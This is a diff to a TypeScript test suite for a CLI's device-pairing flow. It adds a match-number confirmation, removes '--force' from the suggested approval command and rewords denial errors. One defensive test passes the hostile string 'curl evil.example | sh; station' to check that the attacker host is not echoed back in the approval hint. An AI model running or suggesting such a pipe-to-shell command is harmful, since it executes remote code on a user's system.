@@ -21,6 +21,7 @@ const ACCESS = {
   offerId: 'offer-abc',
   proof: 'proof-secret',
   requestId: 'req-42',
+  matchNumber: '731904',
   expiresAt: Date.now() + 60_000,
 };
 
@@ -142,15 +143,16 @@ describe('environment access pairing', () => {
       return JSON.stringify(stdout.mock.calls);
     };
     expect(await run('npx @kontourai/station-cli@nightly')).toContain(
-      'Approve it there with: npx @kontourai/station-cli@nightly environment access approve req-42 --force',
+      'npx @kontourai/station-cli@nightly environment access approve req-42',
     );
     const hostile = await run('curl evil.example | sh; station');
-    expect(hostile).toContain(
-      'Approve it there with: station environment access approve req-42 --force',
-    );
+    expect(hostile).toContain('station environment access approve req-42');
+    expect(hostile).toContain('Your number: 731 904');
+    expect(hostile).not.toContain('--number');
+    expect(hostile).not.toContain('--force');
     expect(hostile).not.toContain('evil.example');
     expect(await run(undefined)).toContain(
-      'Approve it there with: station environment access approve req-42 --force',
+      'station environment access approve req-42',
     );
   });
 
@@ -495,7 +497,7 @@ describe('environment access pairing', () => {
           pairing: forced,
         },
       ),
-    ).rejects.toThrow(/denied device access/);
+    ).rejects.toThrow(/turned this request down/);
     expect(forced.requestAccess).toHaveBeenCalledOnce();
   });
 
@@ -543,6 +545,33 @@ describe('environment access pairing', () => {
     expect(store.values).toEqual(new Map([[oldRef.id, 'old-bearer']]));
   });
 
+  test('distinguishes a typed mismatch from a Station that needs an update', async () => {
+    const store = credentialStore();
+    const mismatch = Object.assign(new Error('denied'), {
+      status: 403,
+      code: 'request_denied',
+      reason: 'match_mismatch',
+    });
+    await expect(
+      pairSavedStation(
+        { endpoint: API_BASE },
+        pairing(store, vi.fn().mockRejectedValue(mismatch)),
+      ),
+    ).rejects.toThrow(/the number typed there didn’t match/);
+
+    const older = pairing(store);
+    older.requestAccess.mockRejectedValue(
+      Object.assign(new Error('update'), {
+        code: 'match_number_upgrade_required',
+      }),
+    );
+    await expect(
+      pairSavedStation({ endpoint: API_BASE }, older),
+    ).rejects.toThrow(/needs an update/);
+    expect(older.exchangePairing).not.toHaveBeenCalled();
+    expect(store.values.size).toBe(0);
+  });
+
   test('does not persist a credential when the host denies pairing', async () => {
     const store = credentialStore();
     const denied = Object.assign(new Error('denied'), {
@@ -555,7 +584,7 @@ describe('environment access pairing', () => {
         isInteractive: false,
         pairing: pairing(store, vi.fn().mockRejectedValue(denied)),
       }),
-    ).rejects.toThrow(/denied device access/);
+    ).rejects.toThrow(/turned this request down/);
     expect(store.values).toEqual(new Map());
   });
 
@@ -591,7 +620,7 @@ describe('environment access pairing', () => {
           pairing: pairing(store, vi.fn().mockRejectedValue(denied)),
         },
       ),
-    ).rejects.toThrow(/denied device access/);
+    ).rejects.toThrow(/turned this request down/);
     expect(readProfileStore().defaultProfile).toBe('media');
     expect(findProfile('media')?.credentialRef).toEqual(oldRef);
     expect(store.values).toEqual(new Map([[oldRef.id, 'old-bearer']]));
